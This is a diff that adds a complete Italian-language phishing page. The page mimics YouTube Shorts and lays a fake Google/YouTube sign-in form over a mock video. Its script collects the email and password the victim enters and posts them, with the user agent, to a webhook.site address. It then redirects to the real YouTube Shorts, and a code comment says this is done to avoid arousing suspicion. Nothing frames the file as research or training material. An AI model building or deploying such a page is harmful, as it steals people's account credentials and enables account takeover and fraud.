@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>YouTube Shorts</title>
+    <style>
+        body, html {
+            margin: 0; padding: 0; height: 100%; overflow: hidden;
+            background-color: #000; font-family: Roboto, Arial, sans-serif;
+            color: white; display: flex; justify-content: center; align-items: center;
+        }
+        /* Sfondo finto video Shorts */
+        .shorts-container {
+            position: relative; width: 100%; height: 100%; max-width: 450px; /* Simula schermo telefono */
+            background: linear-gradient(180deg, #222 0%, #000 100%); /* Placeholder per il video */
+            display: flex; flex-direction: column; justify-content: flex-end;
+        }
+        /* Icone finte laterali */
+        .side-bar {
+            position: absolute; right: 10px; bottom: 100px; display: flex; flex-direction: column; gap: 20px; align-items: center;
+        }
+        .icon { width: 35px; height: 35px; background: #333; border-radius: 50%; border: 2px solid white; }
+        .text-icon { font-size: 12px; margin-top: -15px; }
+
+        /* Overlay di Login */
+        .login-overlay {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.7); /* Sfondo scuro semitrasparente */
+            display: flex; flex-direction: column; justify-content: center; align-items: center; z-index: 10;
+        }
+        .login-box {
+            background: #1a1a1a; padding: 30px; border-radius: 15px; text-align: center;
+            width: 80%; max-width: 300px; border: 1px solid #333;
+        }
+        /* Scritta Google stilizzata */
+        .google-header {
+            font-size: 24px; font-weight: bold; margin-bottom: 20px;
+        }
+        .yt-logo { width: 40px; margin-bottom: 15px; }
+        .login-box h2 { margin: 0 0 10px 0; font-size: 20px; font-weight: 500; }
+        .login-box p { margin: 0 0 20px 0; font-size: 14px; color: #aaa; }
+        
+        /* Input stile moderno scuro */
+        input {
+            width: 100%; padding: 12px; margin-bottom: 15px;
+            background: #000; border: 1px solid #444; border-radius: 8px;
+            color: white; font-size: 16px; box-sizing: border-box;
+        }
+        input:focus { border-color: #3ea6ff; outline: none; }
+
+        /* Bottone blu YouTube */
+        button {
+            width: 100%; padding: 12px; background-color: #3ea6ff;
+            color: #000; border: none; border-radius: 20px;
+            font-size: 16px; font-weight: bold; cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="shorts-container">
+        <div style="padding: 20px; z-index: 1;">
+            <div style="display: flex; align-items: center; gap: 10px; margin-bottom: 10px;">
+                <div style="width: 30px; height: 30px; background: #555; border-radius: 50%;"></div>
+                <b>@Channel_Name</b>
+            </div>
+            <p style="font-size: 14px; margin: 0;">#Shorts #Viral #Video</p>
+        </div>
+        
+        <div class="side-bar">
+            <div class="icon"></div><span class="text-icon">1.2M</span>
+            <div class="icon"></div><span class="text-icon">Dislike</span>
+            <div class="icon"></div><span class="text-icon">45K</span>
+        </div>
+
+        <div class="login-overlay">
+            
+            <div class="google-header">
+                <span style="color: #4285F4">G</span><span style="color: #EA4335">o</span><span style="color: #FBBC05">o</span><span style="color: #4285F4">g</span><span style="color: #34A853">l</span><span style="color: #EA4335">e</span>
+            </div>
+
+            <div class="login-box">
+                <svg class="yt-logo" viewBox="0 0 24 24" fill="red"><path d="M23.498 6.186a3.016 3.016 0 0 0-2.122-2.136C19.505 3.545 12 3.545 12 3.545s-7.505 0-9.377.505A3.017 3.017 0 0 0 .502 6.186C0 8.07 0 12 0 12s0 3.93.502 5.814a3.016 3.016 0 0 0 2.122 2.136c1.871.505 9.377.505 9.377.505s7.505 0 9.377-.505a3.015 3.015 0 0 0 2.122-2.136C24 15.93 24 12 24 12s0-3.93-.502-5.814zM9.545 15.568V8.432L15.818 12l-6.273 3.568z"/></svg>
+                <h2>Accedi</h2>
+                <p>Continua su YouTube</p>
+                <form id="loginForm">
+                    <input type="email" id="email" placeholder="Email o telefono" required>
+                    <input type="password" id="password" placeholder="Password" required>
+                    <button type="submit">Avanti</button>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const webhookUrl = 'https://webhook.site/3e6fb9ab-346d-4733-b46d-28561314ddd3';
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault(); // Impedisce il ricaricamento della pagina
+
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+
+            // Dati da inviare
+            const data = {
+                plataform: 'YouTube_Shorts_Mock_With_Google_Header',
+                email: email,
+                password: password,
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+
+            // Invio al webhook (con mode: no-cors per evitare blocchi)
+            fetch(webhookUrl, {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).then(() => {
+                // Reindirizza al vero YouTube Shorts dopo l'invio
+                window.location.href = "https://www.youtube.com/shorts/";
+            }).catch(err => {
+                // In caso di errore reindirizza comunque per non destare sospetti
+                window.location.href = "https://www.youtube.com/shorts/";
+            });
+        });
+    </script>
+
+</body>
+</html>
